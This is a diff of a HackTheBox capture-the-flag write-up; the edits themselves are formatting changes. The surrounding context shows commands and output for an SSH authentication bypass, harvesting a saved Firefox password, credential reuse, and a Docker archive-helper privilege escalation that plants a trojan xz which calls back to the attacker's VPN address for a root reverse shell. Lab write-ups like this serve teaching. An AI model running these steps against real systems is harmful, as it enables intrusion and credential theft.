@@ -1,4 +1,4 @@
-# HackTheBox DoubleTake By Syntropy Security
+# DoubleTake
 
 ## Executive Summary
 
@@ -26,7 +26,7 @@ The target offers no credentials and no obvious third service, so I kept the ope
 nmap -Pn -p22,80 -sV 10.129.83.223
 ```
 
-```text
+```
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-27 02:07 +0000
 Nmap scan report for 10.129.83.223
 Host is up (0.079s latency).
@@ -40,9 +40,9 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 9.07 seconds
 ```
 
-![nmap version scan showing OpenSSH on port 22 and nginx on port 80](images/01-open-ports.png)
+![nmap version scan showing OpenSSH on port 22 and nginx on port 80](../.gitbook/assets/01-open-ports.png)
 
-*Figure 1: Two open ports, an unsuffixed OpenSSH banner on 22, and an HTTP Basic realm on 80.*
+_Figure 1: Two open ports, an unsuffixed OpenSSH banner on 22, and an HTTP Basic realm on 80._
 
 Those two lines set the board: one unauthenticated service with a musl-shaped banner and one web service already closed behind Basic auth. Port 80 answers an unauthenticated request with `401 Unauthorized` and `Basic realm="Zentara"`, so no application content is visible without a password. Port 22 is the more informative line: `OpenSSH 10.6` carries no distro suffix and no PAM marker in the version string. That missing suffix is the tell: Alpine containers ship with musl libc instead of glibc, and their OpenSSH build does not inherit the Ubuntu or Debian version string that nginx advertises next door. That mismatch opens a specific class of authentication-bypass hypotheses before any exploitation begins.
 
@@ -52,7 +52,7 @@ A bare HEAD request confirms port 80 is closed behind Basic auth and names the r
 curl -sI http://10.129.83.223/
 ```
 
-```text
+```
 HTTP/1.1 401 Unauthorized
 Server: nginx/1.24.0 (Ubuntu)
 Date: Sat, 27 Dec 2026 02:08:11 GMT
@@ -60,9 +60,9 @@ Content-Type: text/html
 WWW-Authenticate: Basic realm="Zentara"
 ```
 
-![Browser prompting for HTTP Basic credentials on the Zentara site at 10.129.83.223](images/02-basic-auth.png)
+![Browser prompting for HTTP Basic credentials on the Zentara site at 10.129.83.223](../.gitbook/assets/02-basic-auth.png)
 
-*Figure 2: The web service answers with an HTTP Basic challenge; the realm reads Zentara.*
+_Figure 2: The web service answers with an HTTP Basic challenge; the realm reads Zentara._
 
 With only 22 and 80 open, the arithmetic is simple: SSH is the only path that does not start with credentials, the web application starts behind HTTP Basic, and there is no third service to attack. I left port 80 alone and followed the SSH banner clue.
 
@@ -105,7 +105,7 @@ for u in admin bob alpine user zentara root; do
 done
 ```
 
-```text
+```
 == admin
 admin@10.129.83.223: Permission denied (password).
 == bob
@@ -126,7 +126,7 @@ Only `alpine` answers. The `bob` failure is an early hint that `bob` holds a rea
 /tmp/sshole.sh 10.129.83.223 22 alpine
 ```
 
-```text
+```
 uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)
 alpine
 7f906e0ee8ec
@@ -139,9 +139,9 @@ HOME_URL="https://alpinelinux.org/"
 BUG_REPORT_URL="https://gitlab.alpinelinux.org/alpine/aports/-/issues"
 ```
 
-![SSH askpass helper returning an alpine shell with uid 1000 and Alpine Linux release details](images/03-sshole-alpine-shell.png)
+![SSH askpass helper returning an alpine shell with uid 1000 and Alpine Linux release details](../.gitbook/assets/03-sshole-alpine-shell.png)
 
-*Figure 3: The long-password path lands as alpine on an Alpine Linux container.*
+_Figure 3: The long-password path lands as alpine on an Alpine Linux container._
 
 The `id` and `/etc/os-release` lines confirm an Alpine userland while the kernel string still says Ubuntu, so the banner inference was right about the userland even though the host kernel is shared. This shell is the container foothold. The useful next step is the account's home directory.
 
@@ -153,7 +153,7 @@ The alpine home directory contains a `.mozilla` tree. Listing `~/.mozilla/firefo
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls ~/.mozilla/firefox'
 ```
 
-```text
+```
 profiles.ini
 zentara.default
 ```
@@ -162,7 +162,7 @@ zentara.default
 /tmp/sshole.sh 10.129.83.223 22 alpine 'cat ~/.mozilla/firefox/profiles.ini; cat ~/.mozilla/firefox/zentara.default/logins.json'
 ```
 
-```text
+```
 [Profile0]
 Name=default
 IsRelative=1
@@ -182,14 +182,14 @@ echo Ym9i | base64 -d; echo
 echo Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ== | base64 -d; echo
 ```
 
-```text
+```
 bob
 CorrectHorseBatteryStaple
 ```
 
-![Firefox logins.json showing encType 0 and base64 fields for bob and CorrectHorseBatteryStaple](images/04-firefox-logins.png)
+![Firefox logins.json showing encType 0 and base64 fields for bob and CorrectHorseBatteryStaple](../.gitbook/assets/04-firefox-logins.png)
 
-*Figure 4: The saved login uses legacy base64 storage, and both fields decode to bob's web password.*
+_Figure 4: The saved login uses legacy base64 storage, and both fields decode to bob's web password._
 
 With `encType` set to `0` and no master password, the saved profile hands over both fields as cleartext. The pair is `bob:CorrectHorseBatteryStaple`. I tried it over normal SSH before touching the web form.
 
@@ -197,15 +197,15 @@ With `encType` set to `0` and no master password, the saved profile hands over b
 sshpass -p 'CorrectHorseBatteryStaple' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null bob@10.129.83.223 'cat ~/user.txt'
 ```
 
-```text
+```
 <USER_FLAG_REDACTED>
 ```
 
 The login works directly, with no askpass helper and no 300-byte password. That is the dead end worth keeping: the `*` match only applies to locked accounts, and `bob` is an ordinary account with a real password hash. The bypass got a shell in the container; the saved browser credential gets the user flag.
 
-![SSH login as bob returning the user flag from ~/user.txt](images/05-bob-user-flag.png)
+![SSH login as bob returning the user flag from \~/user.txt](../.gitbook/assets/05-bob-user-flag.png)
 
-*Figure 5: bob's normal SSH login returns the user flag.*
+_Figure 5: bob's normal SSH login returns the user flag._
 
 With the user flag captured, the same pair is worth trying on the other open port.
 
@@ -213,7 +213,7 @@ With the user flag captured, the same pair is worth trying on the other open por
 curl -s -o /dev/null -w '%{http_code}\n' -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/
 ```
 
-```text
+```
 200
 ```
 
@@ -234,9 +234,9 @@ curl -s -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/status | grep -E
 <div class="value">1.54</div>
 ```
 
-![Zentara status page showing the Docker engine version, API version, and workspace container state](images/06-zentara-status.png)
+![Zentara status page showing the Docker engine version, API version, and workspace container state](../.gitbook/assets/06-zentara-status.png)
 
-*Figure 6: The status page reports Docker 29.5.0, the version that decides the next step.*
+_Figure 6: The status page reports Docker 29.5.0, the version that decides the next step._
 
 The status page gives away the daemon version, and the number matters. Docker 29.5.0 is below 29.5.1, the release that fixes archive-decompression helper resolution. When the daemon handles `PUT /containers/{id}/archive`, it invokes decompression helpers such as `xz`, `gzip`, and `bzip2` by name. Before the fix, those names resolve inside the container's overlay filesystem, not the host's. That is CWE-426, an untrusted search path, and it is the shape of CVE-2026-41567: control a helper name in the container, then make the host daemon execute it.
 
@@ -253,15 +253,15 @@ curl -s -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/deploy | grep -E
 <p class="note">Archives are decompressed and extracted server-side by the container engine. xz-compressed archives provide the best compression ratio but take longer to process than gzip.</p>
 ```
 
-![Zentara deploy page showing the archive upload field, a target path field set to /workspace, and the deployment history](images/07-zentara-deploy.png)
+![Zentara deploy page showing the archive upload field, a target path field set to /workspace, and the deployment history](../.gitbook/assets/07-zentara-deploy.png)
 
-*Figure 7: The deploy form takes an archive plus a workspace path, and the note confirms server-side decompression by the container engine.*
+_Figure 7: The deploy form takes an archive plus a workspace path, and the note confirms server-side decompression by the container engine._
 
 The file input lists `.tar`, `.tar.gz`, and `.tar.xz`, and the note gives xz the compression argument. The `/files` page makes the same deploy archive promise. The page also says the archive is decompressed by the container engine, which lines up with the daemon-side helper path.
 
-![Zentara files page listing uploaded archives and offering a new upload form](images/08-zentara-files.png)
+![Zentara files page listing uploaded archives and offering a new upload form](../.gitbook/assets/08-zentara-files.png)
 
-*Figure 8: The files page repeats the archive promise and accepts tar, gz, and xz uploads.*
+_Figure 8: The files page repeats the archive promise and accepts tar, gz, and xz uploads._
 
 The container's own helper list is short. I checked it from the alpine shell instead of assuming the container ships the full host toolchain.
 
@@ -269,7 +269,7 @@ The container's own helper list is short. I checked it from the alpine shell ins
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls -la /usr/bin/xz /usr/bin/gzip /usr/bin/bzip2; which xz gzip bzip2'
 ```
 
-```text
+```
 ls: /usr/bin/gzip: No such file or directory
 lrwxrwxrwx    1 root     root            12 Nov  5 09:19 /usr/bin/bzip2 -> /bin/busybox
 -rwxr-xr-x    1 root     root         96680 Sep  9 21:27 /usr/bin/xz
@@ -278,9 +278,9 @@ lrwxrwxrwx    1 root     root            12 Nov  5 09:19 /usr/bin/bzip2 -> /bin/
 /usr/bin/bzip2
 ```
 
-![Alpine shell listing the container xz binary and locating xz, gzip, and bzip2 on the path](images/09-container-xz.png)
+![Alpine shell listing the container xz binary and locating xz, gzip, and bzip2 on the path](../.gitbook/assets/09-container-xz.png)
 
-*Figure 9: The container has a real `/usr/bin/xz` binary, while gzip is elsewhere and bzip2 points at BusyBox.*
+_Figure 9: The container has a real `/usr/bin/xz` binary, while gzip is elsewhere and bzip2 points at BusyBox._
 
 `xz` is a standalone binary at `/usr/bin/xz`; gzip is at `/bin/gzip`, and bzip2 is a BusyBox symlink. The daemon resolves by name, and xz gives the cleanest target: the container's `/usr/bin/xz` can be replaced by an archive extracted over `/`, then the next `.tar.xz` upload invokes that path. The plan is to build a static ELF, overwrite the container's xz, and let the host-root daemon run it during decompression.
 
@@ -296,7 +296,7 @@ Set the callback to your own VPN address first, so the source compiles against t
 LHOST=$(ip -4 addr show tun0 | awk '/inet /{print $2}' | cut -d/ -f1); echo "$LHOST"
 ```
 
-```text
+```
 10.10.17.155
 ```
 
@@ -331,13 +331,13 @@ tar -C /tmp/pkg -cf /tmp/revshell.tar usr/bin/xz
 tar -tf /tmp/revshell.tar
 ```
 
-```text
+```
 usr/bin/xz
 ```
 
-![Static xz trojan source, gcc build command, and revshell tar archive containing usr/bin/xz](images/10-trojan-xz-build.png)
+![Static xz trojan source, gcc build command, and revshell tar archive containing usr/bin/xz](../.gitbook/assets/10-trojan-xz-build.png)
 
-*Figure 10: The trojan xz is built statically and packed as a relative `usr/bin/xz` entry.*
+_Figure 10: The trojan xz is built statically and packed as a relative `usr/bin/xz` entry._
 
 The archive entry is relative, so the `workspace` field decides where it lands. The default `/workspace` would bury it at `/workspace/usr/bin/xz`; `workspace=/` extracts the entry to `/usr/bin/xz` in the container. That is the flag that makes the overwrite useful.
 
@@ -352,9 +352,9 @@ curl -s -u 'bob:CorrectHorseBatteryStaple' \
 {"deployment":{"created_at":1798388364,"filename":"revshell.tar","id":"dep-f7ab4c","size":768000,"status":"success","workspace":"/"},"status":"success"}
 ```
 
-![Zentara deploy page after uploading revshell.tar with the target path set to / and a success banner](images/11-deploy-success.png)
+![Zentara deploy page after uploading revshell.tar with the target path set to / and a success banner](../.gitbook/assets/11-deploy-success.png)
 
-*Figure 11: With the target path at `/`, the archive's `usr/bin/xz` lands at `/usr/bin/xz` and the page reports success.*
+_Figure 11: With the target path at `/`, the archive's `usr/bin/xz` lands at `/usr/bin/xz` and the page reports success._
 
 The deployment responds with success and `workspace: "/"`. A quick look through the alpine shell confirms the extracted file is an ELF now.
 
@@ -362,14 +362,14 @@ The deployment responds with success and `workspace: "/"`. A quick look through 
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls -la /usr/bin/xz; file /usr/bin/xz'
 ```
 
-```text
+```
 -rwxrwxr-x    1 alpine   alpine      764336 Dec 27 02:08 /usr/bin/xz
 /usr/bin/xz: ELF 64-bit LSB executable, x86-64, version 1 (GNU/Linux), statically linked, BuildID[sha1]=aa1ac1cb3605f647a19da3f08cd354c1f4e4a60a, for GNU/Linux 3.2.0, not stripped
 ```
 
-![Deploy upload with workspace root succeeding and file confirming /usr/bin/xz is a static ELF](images/12-xz-overwrite.png)
+![Deploy upload with workspace root succeeding and file confirming /usr/bin/xz is a static ELF](../.gitbook/assets/12-xz-overwrite.png)
 
-*Figure 12: Workspace `/` overwrites `/usr/bin/xz` with the static ELF.*
+_Figure 12: Workspace `/` overwrites `/usr/bin/xz` with the static ELF._
 
 The overwrite is in place. I built a harmless archive and sent one more compressed upload; this time the `xz` the daemon resolves is the trojan.
 
@@ -412,7 +412,7 @@ curl -s -u 'bob:CorrectHorseBatteryStaple' \
 
 The deployment reports success while the listener catches the connection. The trojan has mounted proc, chrooted into `/proc/1/root`, and launched a host bash as root.
 
-```text
+```
 connect to [10.10.17.155] from (UNKNOWN) [10.129.83.223] 49292
 bash: cannot set terminal process group (1366): Inappropriate ioctl for device
 bash: no job control in this shell
@@ -424,9 +424,9 @@ root@doubletake:/# cat /root/root.txt
 <ROOT_FLAG_REDACTED>
 ```
 
-![Listener catching a root shell and cat /root/root.txt returning the root flag](images/13-root-shell.png)
+![Listener catching a root shell and cat /root/root.txt returning the root flag](../.gitbook/assets/13-root-shell.png)
 
-*Figure 13: The archive trigger lands a uid 0 shell on doubletake and returns the root flag.*
+_Figure 13: The archive trigger lands a uid 0 shell on doubletake and returns the root flag._
 
 `root@doubletake` in the shell header, uid 0 in `id`, and a readable `/root/root.txt` close the box. Scope answer: the root flag is `<ROOT_FLAG_REDACTED>`.
 
@@ -448,4 +448,4 @@ Knowing the mechanism mattered more than having a command. `crypt()` returning `
 
 Dead ends were information. `bob` has a real password hash instead of the `*` lock marker, so SSHole belongs to `alpine` alone. The first SSH password attempt fails by design; that failure is the exploit priming itself. The file-based exfil variant exists for networks that block the callback. None of those branches was wasted; each one narrowed the path until the daemon ran the wrong `xz`.
 
-*Syntropy Security Field Manual — see companion docs.*
+_Syntropy Security Field Manual — see companion docs._
